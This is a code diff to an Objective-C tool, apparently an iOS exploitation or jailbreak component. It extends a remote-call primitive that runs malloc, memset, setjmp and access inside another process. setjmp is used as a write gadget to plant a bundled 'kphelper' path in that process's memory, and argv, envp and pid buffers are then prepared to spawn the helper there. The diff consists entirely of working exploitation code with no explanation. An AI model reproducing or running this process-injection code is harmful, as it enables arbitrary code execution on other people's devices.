@@ -208,6 +208,13 @@ typedef struct {
                             };
                             const int nItems = (int)(sizeof(items) / sizeof(items[0]));
 
+                            NSString *helperPathObj = [NSBundle.mainBundle.bundlePath stringByAppendingPathComponent:@"kphelper"];
+                            const char *helperCPath = helperPathObj.fileSystemRepresentation;
+                            size_t helperCLen = strlen(helperCPath) + 1;
+                            BOOL helperLocalExists = [NSFileManager.defaultManager fileExistsAtPath:helperPathObj];
+                            [report appendFormat:@"bundle kphelper: path=%s localExists=%d strlen=%zu\n",
+                             helperCPath, helperLocalExists, helperCLen];
+
                             uint8_t strBuf[640];
                             memset(strBuf, 0, sizeof(strBuf));
                             size_t spOff = 0;
@@ -241,15 +248,22 @@ typedef struct {
                             int nStrChunks = (int)((spOff + kKJSpillStride - 1) / kKJSpillStride);
                             if (nStrChunks > 8) strFit = NO;
 
+                            BOOL helperStrFit = (helperCLen > 1 && helperCLen <= 160);
+                            uint8_t helperBuf[160];
+                            memset(helperBuf, 0, sizeof(helperBuf));
+                            if (helperStrFit) {
+                                memcpy(helperBuf, helperCPath, helperCLen);
+                            }
+
                             uint64_t lbuf = 0;
-                            uint64_t ma[1] = { 0x4000 };
+                            uint64_t ma[1] = { 0x8000 };
                             BOOL lmallocOK = KPRSessionCall(&ls, mallocFn, ma, 1,
                                 NULL, 0, 6000, &lbuf, report, "sp.malloc") &&
                                 KPRIsPlausibleUserPtr(lbuf);
 
                             BOOL planted = lmallocOK && strFit;
                             if (planted) {
-                                uint64_t msArgs[3] = { lbuf, 0, 0x4000 };
+                                uint64_t msArgs[3] = { lbuf, 0, 0x8000 };
                                 uint64_t msRet = 0;
                                 planted = KPRSessionCall(&ls, memsetFn, msArgs, 3,
                                     NULL, 0, 6000, &msRet, report, "sp.memset_buf") && msRet == lbuf;
@@ -261,6 +275,18 @@ typedef struct {
                                 uint64_t sret = 0;
                                 planted = KPRSessionCall(&ls, setjmpFn, a1, 1,
                                     data, 10, 6000, &sret, report, "sp.setjmp_str");
+                            }
+
+                            uint64_t helperPathAddr = lbuf + 0x2000;
+                            if (planted && helperStrFit && setjmpFn) {
+                                for (int i = 0; i < 2 && planted; i++) {
+                                    uint64_t hdata[10];
+                                    uint64_t ha[1] = { helperPathAddr + (uint64_t)i * kKJSpillStride };
+                                    memcpy(hdata, helperBuf + (size_t)i * kKJSpillStride, sizeof(hdata));
+                                    uint64_t hsret = 0;
+                                    planted = KPRSessionCall(&ls, setjmpFn, ha, 1,
+                                        hdata, 10, 6000, &hsret, report, "sp.setjmp_helper_path");
+                                }
                             }
 
                             if (!planted) {
@@ -281,27 +307,40 @@ typedef struct {
                                     if (!aok) { accessLoopOK = NO; break; }
                                 }
 
+                                int32_t helperAccRet = -999;
+                                if (accessLoopOK && helperStrFit) {
+                                    uint64_t haa[2] = { helperPathAddr, 1 };
+                                    uint64_t hrr = 0;
+                                    BOOL haok = KPRSessionCall(&ls, accessFn, haa, 2,
+                                        NULL, 0, 5000, &hrr, report, "sp.access_helper");
+                                    helperAccRet = haok ? KPRRetInt32(hrr) : -999;
+                                }
+                                [report appendFormat:@"  [bundle kphelper] mode=1 -> %d\n", helperAccRet];
+
                                 if (!accessLoopOK) {
                                     verdict = @"ACCESS_LOOP_ABORTED";
                                     summary = @"Access check aborted";
                                 } else {
+                                    BOOL useHelper = (helperAccRet == 0);
                                     int bestIdx = -1;
-                                    for (int i = 0; i < nItems; i++) {
-                                        if (items[i].canSpawn && items[i].accRet == 0) {
-                                            bestIdx = i;
-                                            break;
+                                    if (!useHelper) {
+                                        for (int i = 0; i < nItems; i++) {
+                                            if (items[i].canSpawn && items[i].accRet == 0) {
+                                                bestIdx = i;
+                                                break;
+                                            }
                                         }
                                     }
-                                    [report appendFormat:@"Selected spawn candidate index=%d (%s)\n",
-                                     bestIdx, bestIdx >= 0 ? items[bestIdx].path : "none"];
+                                    [report appendFormat:@"Selected spawn candidate useHelper=%d index=%d\n",
+                                     useHelper, bestIdx];
 
-                                    if (bestIdx < 0) {
+                                    if (!useHelper && bestIdx < 0) {
                                         verdict = @"NO_SPAWN_CANDIDATE_BINARY";
                                         summary = @"No known CLI binary with X_OK found; access table saved";
                                     } else {
                                         uint64_t lbufBase = lbuf;
-                                        uint64_t pathAddr = lbufBase + items[bestIdx].off;
-                                        uint64_t arg1Addr = items[bestIdx].arg1Key ? (lbufBase + versionOff) : 0;
+                                        uint64_t pathAddr = useHelper ? helperPathAddr : (lbufBase + items[bestIdx].off);
+                                        uint64_t arg1Addr = (!useHelper && items[bestIdx].arg1Key) ? (lbufBase + versionOff) : 0;
                                         uint64_t argvAddr = lbufBase + 0x520;
                                         uint64_t envpAddr = lbufBase + 0x700;
                                         uint64_t pidOutAddr = lbufBase + 0x500;
